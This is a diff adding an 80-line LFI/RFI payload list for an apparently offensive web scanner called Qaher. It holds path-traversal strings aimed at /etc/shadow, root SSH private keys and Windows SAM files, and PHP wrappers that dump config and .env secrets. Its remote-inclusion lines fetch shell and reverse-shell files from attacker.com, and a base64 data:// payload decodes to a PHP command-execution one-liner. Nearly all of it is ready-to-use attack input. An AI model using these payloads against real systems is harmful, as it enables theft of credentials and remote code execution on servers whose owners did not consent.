@@ -1,0 +1,104 @@
+# ======================================================
+# LFI/RFI Payloads - Local & Remote File Inclusion
+# Description: Path traversal, PHP wrappers, log poisoning, Windows paths, RFI, and more
+# Count: 80 payloads
+# Usage: qaher -target URL -payload payloads/lfi.txt -type lfi
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|platform|severity
+
+# ========== Basic Path Traversal (20) ==========
+../../../../etc/passwd|path_traversal|linux|high
+../../../etc/passwd|path_traversal|linux|high
+../../etc/passwd|path_traversal|linux|high
+../etc/passwd|path_traversal|linux|high
+../../../../etc/shadow|path_traversal|linux|critical
+../../../../etc/issue|path_traversal|linux|medium
+../../../../etc/group|path_traversal|linux|medium
+../../../../etc/hosts|path_traversal|linux|medium
+../../../../etc/hostname|path_traversal|linux|low
+../../../../etc/ssh/sshd_config|path_traversal|linux|high
+../../../../root/.ssh/id_rsa|path_traversal|linux|critical
+../../../../proc/self/environ|path_traversal|linux|high
+../../../../proc/self/fd/0|path_traversal|linux|high
+../../../../proc/self/cmdline|path_traversal|linux|medium
+../../../../var/log/apache2/access.log|path_traversal|linux|high
+../../../../var/log/apache/error.log|path_traversal|linux|high
+..%252f..%252f..%252f..%252fetc/passwd|path_traversal|double_encoded|high
+..%25252f..%25252f..%25252f..%25252fetc/passwd|path_traversal|triple_encoded|high
+..%c0%af..%c0%af..%c0%af..%c0%afetc/passwd|path_traversal|unicode_bypass|high
+....//....//....//....//etc/passwd|path_traversal|dot_bypass|high
+
+# ========== PHP Wrappers (15) ==========
+php://filter/convert.base64-encode/resource=index.php|php_wrapper|php|critical
+php://filter/convert.base64-encode/resource=config.php|php_wrapper|php|critical
+php://filter/convert.base64-encode/resource=wp-config.php|php_wrapper|php|critical
+php://filter/convert.base64-encode/resource=../../../../etc/passwd|php_wrapper|php|critical
+php://filter/convert.base64-encode/resource=/etc/passwd|php_wrapper|php|critical
+php://filter/convert.base64-encode/resource=/var/www/html/config.php|php_wrapper|php|critical
+php://filter/read=convert.base64-encode/resource=db_connect.php|php_wrapper|php|critical
+php://filter/convert.base64-encode/resource=../admin/config.php|php_wrapper|php|critical
+php://filter/read=string.rot13/resource=index.php|php_wrapper|rot13|high
+php://filter/convert.iconv.utf-8.utf-7/resource=index.php|php_wrapper|iconv|high
+php://filter/convert.base64-encode/resource=php://filter/convert.base64-encode/resource=index.php|php_wrapper|nested|high
+php://input|php_wrapper|input|critical
+php://input%00|php_wrapper|null_input|critical
+expect://id|php_wrapper|expect|critical
+php://filter/convert.base64-encode/resource=/var/www/html/.env|php_wrapper|dotenv|critical
+
+# ========== Log Poisoning (5) ==========
+/var/log/apache2/access.log|log_poison|apache|critical
+/var/log/apache/access.log|log_poison|apache|critical
+/var/log/apache2/error.log|log_poison|apache|critical
+/var/log/nginx/access.log|log_poison|nginx|critical
+/var/log/nginx/error.log|log_poison|nginx|critical
+
+# ========== Windows Paths (15) ==========
+C:\Windows\win.ini|windows_path|windows|high
+C:\Windows\system32\drivers\etc\hosts|windows_path|windows|high
+C:\boot.ini|windows_path|windows|medium
+C:\Windows\repair\SAM|windows_path|windows|critical
+C:\Windows\repair\SYSTEM|windows_path|windows|critical
+C:\Windows\System32\license.rtf|windows_path|windows|low
+C:\inetpub\wwwroot\web.config|windows_path|iis|high
+C:\inetpub\wwwroot\Global.asa|windows_path|iis|medium
+C:\inetpub\logs\LogFiles\W3SVC1\*.log|windows_path|iis|high
+C:\Program Files\FileZilla Server\FileZilla Server.xml|windows_path|filezilla|high
+C:\Apache\conf\httpd.conf|windows_path|apache|high
+C:\Program Files\MySQL\my.ini|windows_path|mysql|high
+C:\Program Files\FileZilla Server\FileZilla Server.xml|windows_path|filezilla|high
+..\..\..\..\..\windows\win.ini|windows_path|traverse|high
+..\..\..\..\..\boot.ini|windows_path|traverse|high
+
+# ========== RFI Payloads (10) ==========
+http://attacker.com/shell.txt?|rfi|php|critical
+http://attacker.com/shell.php?cmd=id|rfi|php|critical
+http://attacker.com/evil.txt?|rfi|php|critical
+http://attacker.com/cmd.txt?|rfi|php|critical
+http://attacker.com/php_reverse_shell.txt?|rfi|php|critical
+https://attacker.com/shell.txt?|rfi|https|critical
+http://attacker.com/shell.txt%00|rfi|null_byte|critical
+data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+|rfi|data_wrapper|critical
+data://text/plain,<?php system('id')?>|rfi|data_wrapper2|critical
+php://filter/convert.base64-encode/resource=http://attacker.com/shell.txt|rfi|php_rfi|critical
+
+# ========== Bytecodes (5) ==========
+php://filter/convert.base64-encode/resource=/var/www/html/config.php|bytecode|php|critical
+php://filter/convert.base64-encode/resource=/var/www/config/database.php|bytecode|php|critical
+php://filter/convert.base64-encode/resource=/var/www/application/config/database.php|bytecode|php|critical
+php://filter/convert.base64-encode/resource=/etc/phpmyadmin/config-db.php|bytecode|php|critical
+php://filter/convert.base64-encode/resource=/usr/local/etc/php/conf.ini|bytecode|php|high
+
+# ========== Java/ColdFusion Paths (5) ==========
+WEB-INF/web.xml|java|tomcat|critical
+../../WEB-INF/web.xml|java|tomcat|critical
+META-INF/MANIFEST.MF|java|jar|high
+../../WEB-INF/database.properties|java|tomcat|critical
+../../../../WEB-INF/web.xml|java|tomcat|critical
+
+# ========== Additional LFI bypass (5) ==========
+....//....//....//....//etc/passwd|bypass|php|high
+..;/..;/..;/..;/etc/passwd|bypass|semicolon|high
+..%00/..%00/..%00/..%00/etc/passwd|bypass|null_byte|high
+/etc/passwd|bypass|absolute|high
+....//....//....//....//etc/shadow|bypass|php2|critical
